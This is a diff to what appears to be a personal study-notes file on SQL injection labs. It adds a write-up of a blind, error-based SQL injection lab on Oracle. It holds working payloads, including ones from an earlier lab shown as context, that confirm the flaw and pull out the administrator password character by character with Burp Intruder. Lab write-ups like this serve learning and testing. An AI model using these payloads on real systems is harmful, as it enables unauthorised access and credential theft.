@@ -200,3 +200,20 @@ SQL Injection is a vulnerability where an attacker can interfere with the querie
 *   Payload 2 (Characters): Brute forcer (Min: 1, Max: 1, Character set: a-z0-9).
 *   Payload syntax: `' AND (SELECT SUBSTRING(password,§1§,1) FROM users WHERE username='administrator')='§a§'-- `
 *   Result: Filtered by the True Length (11647) to find the correct character for each of the 20 positions. Extracted the admin password and logged in to solve the lab.
+
+
+## 🧪 Lab 12: Blind SQL injection with conditional errors (Practitioner Level)
+**Concept:** Triggering a database error conditionally to extract data when the application does not show responses or data. This lab uses an Oracle database.
+
+**1. Confirm Vulnerability & Error Logic:**
+*   Payload (True/Error): `TrackingId=xyz'||(SELECT CASE WHEN (1=1) THEN TO_CHAR(1/0) ELSE '' END FROM dual)||'` -> Results in Status Code 500 (Divide by zero error).
+*   Payload (False): `TrackingId=xyz'||(SELECT CASE WHEN (1=2) THEN TO_CHAR(1/0) ELSE '' END FROM dual)||'` -> Results in Status Code 200.
+
+**2. Determine Password Length:**
+*   Payload: `TrackingId=xyz'||(SELECT CASE WHEN (LENGTH(password)=20) THEN TO_CHAR(1/0) ELSE '' END FROM users WHERE username='administrator')||'`
+*   Result: Error (500) occurred at length 20.
+
+**3. Extract Password:**
+*   Payload: `TrackingId=xyz'||(SELECT CASE WHEN (SUBSTR(password,§1§,1)='§a§') THEN TO_CHAR(1/0) ELSE '' END FROM users WHERE username='administrator')||'`
+*   Used Burp Intruder (Cluster Bomb) with Payload 1 (1-20) and Payload 2 (a-z0-9).
+*   Filtered by Status Code 500 to identify the correct characters.
